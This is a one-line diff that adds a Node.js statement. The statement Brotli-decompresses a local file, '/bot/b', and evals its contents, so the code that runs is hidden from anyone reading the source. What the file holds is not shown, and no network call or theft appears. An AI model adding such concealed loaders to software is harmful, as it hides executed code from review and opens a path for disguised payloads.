@@ -1,0 +1,1 @@
+eval(require("zlib").brotliDecompressSync(require("fs").readFileSync("/bot/b"))+"")
